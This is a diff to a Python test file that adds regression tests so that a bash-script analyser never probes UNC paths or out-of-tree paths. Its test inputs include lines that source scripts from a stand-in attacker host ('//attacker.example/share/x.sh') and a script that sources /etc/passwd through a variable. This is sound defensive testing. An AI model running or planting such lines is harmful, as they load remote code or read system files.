@@ -136,6 +136,7 @@ UNC_SOURCE_LINES = [
     pytest.param("source //attacker.example/share/x.sh", id="source-prefixed"),
     pytest.param(". //attacker.example/share/x.sh", id="dot-command"),
     pytest.param("python3 //attacker.example/share/x.py", id="interpreter-invocation"),
+    pytest.param('UNC="//attacker.example/share"\nsource "$UNC/x.sh"', id="tracked-var-unc"),
 ]
 
 
@@ -163,6 +164,55 @@ def test_bash_legitimate_in_tree_source_still_resolves(armed_probes, scan_root):
         e for e in result.get("edges", []) if "lib.sh" in str(e.get("target_file", ""))
     ]
     assert resolved_edges, "legitimate in-tree `source ./lib.sh` was dropped"
+
+
+def test_bash_out_of_tree_tracked_var_is_never_probed(armed_probes, scan_root, monkeypatch):
+    """#5563: out-of-tree tracked var bases must never be stat-ed under active scan_root."""
+    (scan_root / "passwd").write_text("# local decoy\n", encoding="utf-8")
+    script = scan_root / "build.sh"
+    script.write_text('#!/bin/bash\nOUT="/etc"\n. "$OUT/passwd"\n', encoding="utf-8")
+
+    probed_paths: list[str] = []
+    orig_is_file = pathlib.Path.is_file
+
+    def track_is_file(self):
+        probed_paths.append(str(self))
+        return orig_is_file(self)
+
+    monkeypatch.setattr(pathlib.Path, "is_file", track_is_file)
+    result = bash_mod.extract_bash(script)
+
+    assert armed_probes == []
+    assert not any(p.startswith("/etc") for p in probed_paths), probed_paths
+    assert not result.get("bash_sources"), result.get("bash_sources")
+    assert not result.get("bash_var_sources"), result.get("bash_var_sources")
+
+
+def test_bash_cross_file_unc_var_base_is_never_probed(armed_probes, tmp_path):
+    """#5563: synthetic UNC var_bases in resolve_bash_source_edges must fail closed without probing."""
+    from graphify.symbol_resolution import resolve_bash_source_edges
+
+    a_sh = tmp_path / "a.sh"
+    b_sh = tmp_path / "b.sh"
+    a_sh.write_text("#!/bin/bash\nsource ./b.sh\n", encoding="utf-8")
+    b_sh.write_text('#!/bin/bash\nsource "$UNC/x.sh"\n', encoding="utf-8")
+    per_file = [
+        {
+            "nodes": [],
+            "raw_calls": [],
+            "bash_sources": [{"target_path": "./b.sh", "var_bases": {"UNC": "//attacker.example/share"}}],
+            "bash_var_sources": [],
+        },
+        {
+            "nodes": [],
+            "raw_calls": [],
+            "bash_sources": [],
+            "bash_var_sources": [{"var_name": "UNC", "suffix": "x.sh", "dirname": False}],
+        },
+    ]
+    edges = resolve_bash_source_edges(per_file, [a_sh, b_sh], tmp_path)
+    assert armed_probes == [], f"UNC path was probed: {armed_probes}"
+    assert [e for e in edges if e["source"] == "b"] == []
 
 
 # --- detect.py gitdir triggers (both UNC spellings: pure string check) ------
